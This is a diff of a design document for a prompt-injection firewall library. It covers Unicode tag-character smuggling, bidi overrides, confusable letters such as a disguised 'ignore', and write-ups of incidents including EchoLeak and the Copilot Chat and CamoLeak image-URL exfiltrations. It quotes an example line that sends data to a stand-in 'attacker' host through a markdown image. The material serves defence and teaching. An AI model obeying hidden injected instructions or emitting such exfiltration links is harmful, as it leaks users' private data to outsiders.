@@ -108,22 +108,22 @@ class Finding(BaseModel):
     evidence: str = ""
 ```
 
-and `decide()` never mixes the two:
+and the policy never mixes the two:
 
 ```python
+def forcing(findings, policy):
+    threshold = max(policy.block_threshold, Severity.LOW)
+    return tuple(f for f in findings
+                 if f.invariant or f.severity >= threshold)
+
+
 def decide(findings, policy):
-    if any(finding.invariant for finding in findings):
-        return Decision.BLOCK
-
-    scored = [f.severity for f in findings
-              if not f.invariant and f.severity > Severity.INFO]
-    if scored and max(scored) >= policy.block_threshold:
-        return Decision.BLOCK
-
-    return Decision.ALLOW
+    return Decision.BLOCK if forcing(findings, policy) else Decision.ALLOW
 ```
 
 An invariant finding blocks regardless of threshold. A scored finding is compared against policy. Turning the threshold down cannot disable an invariant, and turning it up cannot make a guess into a guarantee.
+
+What `forcing()` returns is also the answer to "why was this blocked", and the verdict carries it as `blocked_by`.
 
 ## Unicode as a smuggling channel
 
@@ -140,9 +140,17 @@ cl100k_base:  102 tokens, roundtrip exact, 32/32 tag characters survive
 
 The codepoints are not dropped by the tokenizer. They survive encode and decode intact and cost roughly three to four tokens each. That is the entire basis for treating the block as a smuggling channel, and it is a measurement with a date on it rather than a claim.
 
-**What cannot be established:** whether current production clients strip them. The primary source for a model acting on tag-encoded instructions is Rehberger, 14 January 2024, demonstrating ChatGPT following hidden tag instructions and recommending filtering at both prompt and response time. That writeup carries no dated update on which vendors now filter. So this document does not say "LLMs read invisible text" in the present tense. It says the codepoints survive tokenization (measured, dated), at least one production client acted on them (cited, dated 2024), and client-side filtering is vendor-specific and moving.
+**What cannot be established:** whether current production clients strip them. The primary source for a model acting on tag-encoded instructions is Riley Goodside, 11 January 2024, whose demonstration had ChatGPT follow hidden tag instructions and draw an image. Rehberger's writeup of 14 January credits it and recommends filtering at both prompt and response time. It carries no dated update on which vendors now filter. A test by FireTail in September 2025 found that ChatGPT, Copilot, and Claude appeared to strip the characters, while Gemini, Grok, and DeepSeek still read them. So this document does not say "LLMs read invisible text" in the present tense. It says the codepoints survive tokenization (measured, dated), at least one production client acted on them (cited, dated 2024), and client-side filtering is vendor-specific and moving.
 
 Which is exactly why the firewall normalizes rather than trusting the client.
+
+The block has one everyday use. The flags of England, Scotland, and Wales are a black flag followed by tag characters that spell `gbeng`, `gbsct`, or `gbwls`. Those three sequences are set aside before anything is recovered, and any other tag character is a finding.
+
+### Characters that are not drawn
+
+The zero-width space is the famous one, and a filter that knows five or six of its relatives misses hundreds. Unicode keeps the list as a property, `Default_Ignorable_Code_Point`: soft hyphens, joiners, variation selectors, Hangul fillers, musical formatting, and a range of code points that are reserved to be invisible when they are assigned. Any of them breaks up a word for a matcher and changes nothing for a reader.
+
+`normalize` strips the whole property. It does not report the one variation selector an ordinary emoji carries, because a rule that fires on every heart is a rule nobody reads.
 
 ### Bidi controls and Trojan Source
 
@@ -155,15 +163,30 @@ It is **two CVEs and they should not be collapsed**:
 
 The authors' own statement of the mechanism: compilers adhere to the logical ordering of source tokens, not the visual order. Source code that reads one way to a reviewer compiles another way. The same gap applies to a prompt: what a human reviewer sees in a document is not what the tokenizer receives.
 
+These characters are also how Hebrew and Arabic are written next to Latin text, so what counts is how far a control can move the words. A direction mark such as `U+200F` nudges the punctuation beside it and is reported as `LOW`. An embedding or an isolate, which phones put around a pasted number, is `MEDIUM`. An override, `U+202D` or `U+202E`, can print a sentence backwards, no ordinary text needs one, and it is `HIGH`.
+
 ### Confusables
 
 Cyrillic `о` (`U+043E`) is not Latin `o` (`U+006F`). "ignоre" with one Cyrillic character does not match `ignore` in any byte comparison and reads identically to a human. NFKC normalization does not fold these, because they are genuinely different characters, so the firewall carries an explicit fold table.
 
-### Why normalization reports instead of decides
+The table starts from `confusables.txt`, the list Unicode publishes. It takes the characters from seven alphabets that the list maps to one ASCII letter or digit and that NFKC leaves alone. It adds the small capitals, with the five Cyrillic letters drawn like them, and the white-on-black letters in circles and squares. The lunate sigmas `U+03F2` and `U+03F9`, drawn like `c` and `C`, are folded before NFKC runs, because it turns them into an ordinary sigma. Two things about that list matter once you use it:
 
-`normalize` never blocks. It produces a shadow reading and a list of findings, and the original text is what gets sent to the model unless policy selects sanitization.
+- **It treats `I`, `l`, and `1` as one shape**, and writes all of them as `l`. That is fine for comparing two strings and no use for reading a word, because "lgnore" is not "Ignore". Here a look-alike drawn like a capital `I` is folded to `I`. Egress compares rather than reads, so it does treat `1`, `I`, and `l` as the same character there, and `0` and `O` as well.
+- **It has letters that are ordinary somewhere.** The dotless `ı` and the thorn `þ` are left out of the table, because Turkish and Icelandic use them next to plain Latin letters in every sentence.
+
+None of this folding touches a host name. A browser sends `royalmaıl.com`, with a dotless `ı`, to a different server than `royalmail.com`, so the URL rule compares hosts exactly as they are written.
+
+The finding weighs as much as the letter can hide. A look-alike inside a Latin word is a disguise, and it is `MEDIUM`. A ticket written in Russian or Greek is full of the same characters and hides nothing, so there it is `LOW`.
+
+Letters can also be Latin and in costume: fullwidth `Ｉｇｎｏｒｅ`, mathematical bold, or in an outlined circle or square. NFKC does fold those, and the layer reports them as `LOW` when there are two or more in a row. One alone is left out, because half the web writes its copyright sign as a circled c.
+
+### Why normalization reports instead of rewriting
+
+`normalize` never changes your text. It produces a shadow reading and a list of findings, and the original text is what gets sent to the model.
 
 Two reasons. Silently rewriting a user's content is its own bug, and a firewall that alters what the model sees has changed the thing it was supposed to be protecting. But the bigger one: **the fact that normalization was needed is itself the signal.** A support ticket containing 200 tag-block characters is suspicious whatever those characters decode to. The finding fires even when the decoded payload is harmless.
+
+The findings are scored, so the policy decides what they are worth. At the default threshold only the `HIGH` ones block without help from another layer: a message in the tag block, a direction override, a text too large to decode, and an encoded blob that was not read to the end. The rest say that something was hidden and leave the decision to the layers that read what it was.
 
 ## Real world incidents
 
@@ -179,13 +202,13 @@ Microsoft's director of communications confirmed the leaked prompt was genuine a
 
 ### Chevrolet of Watsonville, December 2023
 
-AI Incident Database incident 622. 18 December 2023. Chris Bakke prompted a dealership chatbot supplied by Fullpath, and it replied:
+AI Incident Database incident 622. 17 December 2023. Chris Bakke prompted a dealership chatbot supplied by Fullpath, and it replied:
 
 > That's a deal, and that's a legally binding offer, no takesies backsies.
 
 Eight cited reports, including a writeup by Fullpath's own CEO Aharon Horwitz. The facts hold.
 
-**The folklore is in the moral.** The common retelling is that a dealership was tricked into selling a car for one dollar. **No car was sold. No obligation existed. A chatbot cannot bind a dealership.** Anyone implying the dealership was on the hook for $80,000 is repeating exactly the story this check was supposed to catch.
+**The folklore is in the moral.** The common retelling is that a dealership was tricked into selling a car for one dollar. **No car was sold. No obligation existed.** The offer was an obvious joke. A chatbot's words can still cost its operator money: in February 2024 a Canadian tribunal made Air Canada pay for wrong advice its chatbot had given a customer (*Moffatt v. Air Canada*). Anyone implying the dealership was on the hook for $80,000 is repeating exactly the story this check was supposed to catch.
 
 What it actually demonstrates is an LLM emitting a commitment its operator never authorized, in public, at scale. That is output handling and excessive agency, not fraud. Note also that the vendor is Fullpath. Not GM, not the dealership.
 
@@ -214,7 +237,7 @@ That is a declination. It also answers a question nobody asked. The report was n
 
 ### Microsoft 365 Copilot, "EchoLeak", June 2025
 
-`CVE-2025-32711`, found by Aim Security, published 11 June 2025. NVD describes it as "Ai command injection in M365 Copilot allows an unauthorized attacker to disclose information over a network", classified `CWE-74`. **Zero-click via a crafted email**, and that part is confirmed and load-bearing: the victim did nothing.
+`CVE-2025-32711`, found by Aim Security, published 11 June 2025. NVD describes it as "Ai command injection in M365 Copilot allows an unauthorized attacker to disclose information over a network", classified `CWE-74`. **Zero-click via a crafted email**, and that part is confirmed and load-bearing: the victim clicked nothing. An ordinary question to Copilot was enough to pull the email into its context.
 
 **The severity is disputed and this document will not launder it.** The vendor and most press report CVSS **9.3, critical**. NVD's own primary score is **7.5**, with vector:
 
@@ -222,9 +245,9 @@ That is a declination. It also answers a question nobody asked. The report was n
 CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
 ```
 
-The gap is a scope call, `S:C` against `S:U`. Cite the vector, or cite both numbers and say who assigned which. Printing 9.3 alone as if it were uncontested is how a disputed number becomes folklore.
+The vendor's vector differs from that one in two places: it has `S:C`, because the damage crosses into another component, and `I:L`, because it counts a small effect on integrity. The first alone would make 8.6, and both together make 9.3. Cite the vector, or cite both numbers and say who assigned which. Printing 9.3 alone as if it were uncontested is how a disputed number becomes folklore.
 
-**The lesson:** this is the shape `toolauth` exists for. The email was untrusted content, the agent acted on it, and the action carried data out. Taint propagation refuses that action without ever needing to decide whether the email "looked malicious."
+**The lesson:** this is the shape `egress` exists for, because no tool was called. The email was untrusted content, the model wrote the data into the address of an image, and the browser fetched it through a Microsoft Teams address that the page's Content Security Policy allowed. The URL rule refuses an unlisted host, and the canary check looks for registered secrets in the address of a listed one, without ever needing to decide whether the email "looked malicious."
 
 ### GitHub Copilot Chat, 2024 and 2025
 
@@ -232,9 +255,9 @@ The gap is a scope call, `S:C` against `S:U`. Cite the vector, or cite both numb
 
 *2024, the VS Code extension.* Rehberger reported it 25 February 2024, confirmed 6 March, fixed 12 June 2024. Injected content in source code caused the model to emit `![x](https://attacker/?q=DATA)`. The client auto-fetched on render. The fix: Copilot Chat stopped rendering markdown images.
 
-*2025, "CamoLeak" on github.com.* Omer Mayraz of Legit Security, via HackerOne, CVSS 9.6. It bypassed the 2024 fix by routing through **GitHub's own Camo image proxy** using pre-signed URLs, base16-encoding stolen private repository content one character per image request. The fix: image rendering disabled in Copilot Chat entirely, 14 August.
+*2025, "CamoLeak" on github.com.* Omer Mayraz of Legit Security, via HackerOne, CVSS 9.6. The website still rendered images, and its Content Security Policy only let them load from GitHub's own domains. The attack got past that by routing through **GitHub's own Camo image proxy** using pre-signed URLs, one for each letter and symbol, so stolen private repository content left one character per image request. The fix: image rendering disabled in Copilot Chat entirely, 14 August.
 
-**The lesson is the pairing.** The 2024 fix drew a domain-trust boundary. The 2025 attack walked straight through it using the vendor's own trusted domain. Egress control that trusts a proxy is not egress control. This is why `egress.py` allowlists hosts and then still checks the query string and path of allowlisted URLs against the canary matcher.
+**The lesson is the pairing.** The 2024 fix stopped rendering images. The website kept them behind a domain-trust boundary, and the 2025 attack walked straight through it using the vendor's own trusted domain. Egress control that trusts a proxy is not egress control. This is why `egress.py` allowlists hosts and then still checks the query string and path of allowlisted URLs against the canary matcher.
 
 ## Common pitfalls
 
@@ -248,7 +271,8 @@ prompt = f"Summarize:\n{ticket}"
 prompt = f"### DOCUMENT ###\n{ticket}\n### END ###"
 
 # right: the boundary is unpredictable per request
-ctx = Context().system("Summarize.").data(ticket, origin = Origin("ticket", "8814"))
+origin = Origin(channel = "ticket", ref = "8814")
+ctx = Context().system("Summarize.").data(ticket, origin = origin)
 prompt = firewall.render(ctx)
 ```
 
@@ -293,14 +317,15 @@ verdict = firewall.inspect_egress(reply, ctx)
 # wrong: misses the tool argument, and misses every encoding
 escaped = secret in reply.text
 
-# right: the same matcher the egress layer uses, over every surface
-probe = EgressLayer(canaries = (secret, ))
-escaped = any(f.rule == RULE_CANARY_LEAK
-              for surface in egress_surfaces(reply)
-              for f in probe.inspect_text(surface))
+# better: every part of the reply, in every form the matcher knows
+findings = EgressLayer(canaries = (secret, )).inspect_reply(reply)
+
+# right, if the agent can be asked twice: what it says without a secret
+# cannot be carrying one
+escaped = reply != MockAgent(secret = "").respond(prompt)
 ```
 
-That second one is not hypothetical. The arena shipped the wrong version, and it told players "The secret stayed in." while the secret left through `send_email`. An audit caught it. `03-IMPLEMENTATION.md` has the full story.
+The first one tells you "The secret stayed in." while the secret leaves through `send_email`. The second is what the firewall itself uses, and it cannot grade its own work: a form it does not know is a form it does not report. The arena uses the third, and `03-IMPLEMENTATION.md` explains why.
 
 ## How the concepts relate
 
@@ -344,10 +369,10 @@ The dependency worth noticing: **tool auth depends on provenance**, because tain
 
 | Framework | Identifier | Relevance |
 |---|---|---|
-| OWASP GenAI Top 10 | `LLM01:2025 Prompt Injection` | Top entry, second consecutive edition. 2025 was current as of a check on 2026-08-13 with no successor in progress |
-| OWASP GenAI Top 10 | `LLM02:2025 Sensitive Information Disclosure` | What the egress layer answers |
-| OWASP GenAI Top 10 | `LLM06:2025 Excessive Agency` | What tool authorization answers, and what Chevrolet demonstrated |
-| CWE | `CWE-74` Injection | The class NVD assigned to `CVE-2025-32711` |
+| OWASP GenAI Top 10 | `LLM01:2026 Prompt Injection` | Top entry, third consecutive edition. The 2026 edition was published on 4 August 2026 |
+| OWASP GenAI Top 10 | `LLM02:2026 Sensitive Information Disclosure` | What the egress layer answers |
+| OWASP GenAI Top 10 | `LLM03:2026 Excessive Agency` | What tool authorization answers, and what Chevrolet demonstrated |
+| CWE | `CWE-74` Injection | The class Microsoft assigned to `CVE-2025-32711` |
 | CWE | `CWE-77` Command Injection | Cited for the agentic variants |
 | MITRE ATLAS | `AML.T0051` LLM Prompt Injection | The technique |
 | MITRE ATLAS | `AML.T0057` LLM Data Leakage | The objective in Slack AI and CamoLeak |
@@ -379,19 +404,19 @@ Write the year into the OWASP identifier. An undated "LLM01" silently rots when 
 
 4. Either the benign corpus is too easy, or the benign cases sit somewhere the rule cannot fire. **This project shipped the second one.** Every adversarially-benign case was in a USER span, which `ingress` skips, so the measurement was reading a `continue` statement. The true rate on realistic DATA content was 80%.
 
-5. `normalize` catches it through `embedded_decodes`, which scans for runs of codec-alphabet characters inside larger text. With whole-span decoding only, `_mostly` requires the entire span to be in the alphabet, so prose plus a blob fails the check and the payload is never decoded. It then passes ingress, because ingress only ever sees the visible prose.
+5. `ingress` blocks it. It matches against every reading of the span, and one of those is `embedded_decodes`, which finds the runs of codec characters inside a larger text and decodes each one. `normalize` reports the blob as well, as a `MEDIUM` finding that does not block by itself. With whole-span decoding only, prose plus a blob is not valid base64, so nothing is decoded and ingress only ever sees the visible prose.
 
-6. Because an allowlisted host can still be the exfiltration channel. That is precisely what CamoLeak did: it routed through GitHub's own Camo proxy, a domain the previous fix trusted. Host allowlisting answers "where is this going", not "what is in it".
+6. Because an allowlisted host can still be the exfiltration channel. That is precisely what CamoLeak did: it routed through GitHub's own Camo proxy, a domain that GitHub's Content Security Policy trusted. Host allowlisting answers "where is this going", not "what is in it".
 
 </details>
 
 ## Further reading
 
 **Essential**
-- [OWASP GenAI Top 10](https://genai.owasp.org) for `LLM01:2025`
+- [OWASP GenAI Top 10](https://genai.owasp.org) for `LLM01:2026`
 - [Trojan Source](https://trojansource.codes), Boucher and Anderson, for `CVE-2021-42574` and `CVE-2021-42694`
-- Simon Willison's [prompt injection series](https://simonwillison.net/tags/prompt-injection/), which named the problem and has been consistently right about why it stays unsolved
-- [Embrace The Red](https://embracethered.com), Johann Rehberger, for the tag block and both Copilot Chat incidents
+- Simon Willison's [prompt injection series](https://simonwillison.net/tags/prompt-injection/), which made the name stick and has been consistently right about why it stays unsolved
+- [Embrace The Red](https://embracethered.com), Johann Rehberger, for the tag block and the 2024 Copilot Chat incident. CamoLeak is on the [Legit Security blog](https://www.legitsecurity.com/blog/camoleak-critical-github-copilot-vulnerability-leaks-private-source-code)
 
 **Incidents**
 - [`CVE-2025-32711`](https://nvd.nist.gov/vuln/detail/CVE-2025-32711) on NVD, and read the vector rather than the headline number
